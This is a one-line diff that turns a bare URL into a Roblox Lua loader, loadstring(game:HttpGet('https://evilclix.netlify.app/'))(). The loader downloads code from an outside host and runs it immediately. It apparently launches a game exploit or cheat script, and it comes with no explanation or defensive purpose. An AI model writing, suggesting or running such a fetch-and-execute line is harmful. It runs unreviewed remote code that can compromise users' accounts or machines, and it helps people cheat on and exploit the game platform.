@@ -1,1 +1,1 @@
-https://evilclix.netlify.app/
+loadstring(game:HttpGet("https://evilclix.netlify.app/"))()
